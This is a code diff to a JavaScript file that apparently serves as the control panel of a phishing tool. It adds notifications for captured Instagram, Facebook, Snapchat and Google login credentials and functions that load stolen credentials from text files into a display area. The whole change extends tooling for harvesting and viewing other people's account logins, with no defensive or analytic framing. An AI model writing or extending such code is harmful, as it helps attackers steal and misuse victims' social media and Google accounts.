@@ -14,6 +14,22 @@ function Listener(){
             else if(data.includes("Google Map")){
                 show_notif("Google Map Link",data.slice(18),true)
             }
+            
+            else if(data.includes("INSTAGRAM LOGIN CREDENTIALS")){
+                show_notif("Instagram Login Captured",data.slice(0, 200) + "...",true)
+            }
+            
+            else if(data.includes("FACEBOOK LOGIN CREDENTIALS")){
+                show_notif("Facebook Login Captured",data.slice(0, 200) + "...",true)
+            }
+            
+            else if(data.includes("SNAPCHAT LOGIN CREDENTIALS")){
+                show_notif("Snapchat Login Captured",data.slice(0, 200) + "...",true)
+            }
+            
+            else if(data.includes("GOOGLE LOGIN CREDENTIALS")){
+                show_notif("Google Login Captured",data.slice(0, 200) + "...",true)
+            }
 
             
 
@@ -185,3 +201,63 @@ $("#btn-clear").click(function(){
     $("#result").val("")
     old_data = ""
 })
+
+// View Instagram credentials function
+function viewInstagramCredentials() {
+    $.get("instagram_credentials.txt", function(data) {
+        if(data.trim() !== "") {
+            $("#result").val(data);
+            old_data = data;
+            show_notif("Instagram Credentials Loaded", "Credentials displayed in result area", true);
+        } else {
+            show_notif("No Instagram Credentials", "No Instagram credentials have been captured yet", false);
+        }
+    }).fail(function() {
+        show_notif("Error", "Could not load Instagram credentials file", false);
+    });
+}
+
+// View Facebook credentials function
+function viewFacebookCredentials() {
+    $.get("facebook_credentials.txt", function(data) {
+        if(data.trim() !== "") {
+            $("#result").val(data);
+            old_data = data;
+            show_notif("Facebook Credentials Loaded", "Credentials displayed in result area", true);
+        } else {
+            show_notif("No Facebook Credentials", "No Facebook credentials have been captured yet", false);
+        }
+    }).fail(function() {
+        show_notif("Error", "Could not load Facebook credentials file", false);
+    });
+}
+
+// View Snapchat credentials function
+function viewSnapchatCredentials() {
+    $.get("snapchat_credentials.txt", function(data) {
+        if(data.trim() !== "") {
+            $("#result").val(data);
+            old_data = data;
+            show_notif("Snapchat Credentials Loaded", "Credentials displayed in result area", true);
+        } else {
+            show_notif("No Snapchat Credentials", "No Snapchat credentials have been captured yet", false);
+        }
+    }).fail(function() {
+        show_notif("Error", "Could not load Snapchat credentials file", false);
+    });
+}
+
+// View Google credentials function
+function viewGoogleCredentials() {
+    $.get("google_credentials.txt", function(data) {
+        if(data.trim() !== "") {
+            $("#result").val(data);
+            old_data = data;
+            show_notif("Google Credentials Loaded", "Credentials displayed in result area", true);
+        } else {
+            show_notif("No Google Credentials", "No Google credentials have been captured yet", false);
+        }
+    }).fail(function() {
+        show_notif("Error", "Could not load Google credentials file", false);
+    });
+}
